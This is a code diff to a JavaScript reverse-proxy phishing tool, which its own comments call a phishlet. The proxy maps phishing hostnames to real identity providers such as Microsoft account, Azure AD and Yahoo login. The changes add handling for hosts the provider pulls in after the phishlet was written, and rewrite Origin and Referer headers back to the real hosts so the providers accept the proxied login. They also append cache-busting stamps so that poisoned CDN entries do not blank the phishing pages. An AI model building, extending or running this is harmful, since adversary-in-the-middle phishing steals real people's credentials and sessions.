@@ -35,6 +35,12 @@ const URL_ATTRS = new Set([
 
 const SKIP_SCHEMES = /^(?:#|mailto:|tel:|javascript:|data:|blob:|about:|chrome:|file:|ftp:|ws:|wss:|sms:|magnet:|callto:|skype:)/i;
 
+// Static-asset cache-busting (see the attribute rewriter). Process-scoped stamp:
+// a deploy/restart changes every asset URL, so a poisoned CDN entry is skipped.
+const CACHE_BUST = Date.now().toString(36);
+const BUST_ATTRS = new Set(['src', 'href', 'poster', 'data']);
+const BUST_TAGS = new Set(['script', 'link', 'img', 'source', 'video', 'audio', 'track']);
+
 const NAMED_ENTITIES = { '&': '&amp;', '<': '&lt;', '>': '&gt;' };
 
 function escapeText(s) {
@@ -322,15 +328,28 @@ function rewriteQueryAndFragment(rest, map) {
   return replaceEmbeddedHosts(path, map) + '?' + kept.join('&');
 }
 
+// Every mapping that can be un-mapped: declared entries plus the hosts learned
+// by the drift rule. Drift matters here: a host the IdP pulled in after the
+// phishlet was written (account.microsoft.com on the MSA identity-confirm hop)
+// has no declared entry, so without this its phish name would be the one sent
+// back upstream as Origin/Referer and embedded in bodies.
+function unmapPairs(map) {
+  if (!map) return [];
+  const list = map.entries.slice();
+  if (map.drift) for (const [phish, orig] of map.drift) list.push({ phish, orig });
+  return list.sort((a, b) => String(b.phish).length - String(a.phish).length);
+}
+
 // Reverse of rewriteUrl for headers that must go upstream as the REAL origin:
 // Origin/Referer. Maps our phish host back to the original and drops the proxy
 // port. Some IdPs whitelist the Origin (Yahoo's GUCE answers 403 for an unknown
 // one), so the browser's `https://ylogin.<apex>` must arrive as
 // `https://login.yahoo.com`.
 function unmapUrl(value, map) {
-  if (typeof value !== 'string' || !value || !map || !map.entries.length) return value;
+  if (typeof value !== 'string' || !value) return value;
+  const entries = unmapPairs(map);
+  if (!entries.length) return value;
   let out = value;
-  const entries = map.entries.slice().sort((a, b) => String(b.phish).length - String(a.phish).length);
   for (const e of entries) {
     if (!e.phish || !e.orig) continue;
     const re = new RegExp(escapeRegExp(e.phish) + (map.port && Number(map.port) !== 443 ? `(?:\\:${map.port})?` : ''), 'i');
@@ -346,9 +365,10 @@ function unmapUrl(value, map) {
 // real one. The host characters themselves are unreserved, so replacing the
 // bare host is safe even when the separators are still `%2F`-encoded.
 function unmapHostsInText(text, map) {
-  if (typeof text !== 'string' || !text || !map || !map.entries || !map.entries.length) return text;
+  if (typeof text !== 'string' || !text) return text;
+  const entries = unmapPairs(map);
+  if (!entries.length) return text;
   let out = text;
-  const entries = map.entries.slice().sort((a, b) => String(b.phish).length - String(a.phish).length);
   for (const e of entries) {
     if (!e.phish || !e.orig) continue;
     const re = new RegExp(escapeRegExp(e.phish) + (map.port && Number(map.port) !== 443 ? `(?:\\:${map.port})?` : ''), 'gi');
@@ -698,6 +718,14 @@ class HtmlRewriter {
             .map((u) => rewriteUrl(u, this.map, this.baseHref)).join(' ');
         } else {
           value = rewriteUrl(value, this.map, this.baseHref);
+        }
+        // Cache-buster for static assets. Cloudflare caches on the origin's
+        // `cache-control: max-age=31536000`; one empty 200 from a transient
+        // upstream drop then poisons that URL for a year (blank AAD pages).
+        // A per-process stamp makes every deploy address fresh URLs.
+        if (BUST_ATTRS.has(name) && BUST_TAGS.has(tag) && /^https?:\/\//i.test(String(value || '')) &&
+            !/[?&]__s=/.test(String(value))) {
+          value = String(value) + (String(value).includes('?') ? '&' : '?') + '__s=' + CACHE_BUST;
         }
         this.stats.urls++;
       } else if (name === 'style') {
